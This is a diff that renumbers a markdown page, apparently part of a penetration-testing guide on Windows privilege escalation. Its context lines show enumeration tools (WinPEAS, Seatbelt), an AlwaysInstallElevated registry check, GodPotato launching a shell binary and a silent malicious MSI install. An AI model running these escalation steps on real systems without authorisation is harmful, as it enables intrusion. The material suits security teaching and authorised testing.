@@ -1,8 +1,8 @@
-# 12 — Windows Privilege Escalation
+# 11 — Windows Privilege Escalation
 
 [← Back to index](README.md)
 
-## 12.1 Automated Enumeration
+## 11.1 Automated Enumeration
 
 ```powershell
 # WinPEAS — most comprehensive
@@ -17,7 +17,7 @@ Invoke-AllChecks
 .\Seatbelt.exe -group=all
 ```
 
-## 12.2 Manual Enumeration Checklist
+## 11.2 Manual Enumeration Checklist
 
 ```powershell
 # Identity and privileges
@@ -50,7 +50,7 @@ reg query HKLM\SOFTWARE\Policies\Microsoft\Windows\Installer /v AlwaysInstallEle
 ipconfig /all && netstat -ano
 ```
 
-## 12.3 Token Privilege Abuse
+## 11.3 Token Privilege Abuse
 
 | Privilege | Exploit | Tool |
 |-----------|---------|------|
@@ -77,7 +77,7 @@ whoami /priv
 .\GodPotato.exe -cmd 'C:\Temp\shell.exe'
 ```
 
-## 12.4 Service Exploitation
+## 11.4 Service Exploitation
 
 ```powershell
 # Unquoted service path
@@ -98,4 +98,4 @@ msiexec /quiet /qn /i C:\Temp\privesc.msi
 
 ---
 
-[← Prev: 11 — Linux Privilege Escalation](11-linux-privilege-escalation.md) | [Next: 13 — Password Attacks →](13-password-attacks.md)
+[← Prev: 10 — Linux Privilege Escalation](11-linux-privilege-escalation.md) | [Next: 12 — Password Attacks →](13-password-attacks.md)
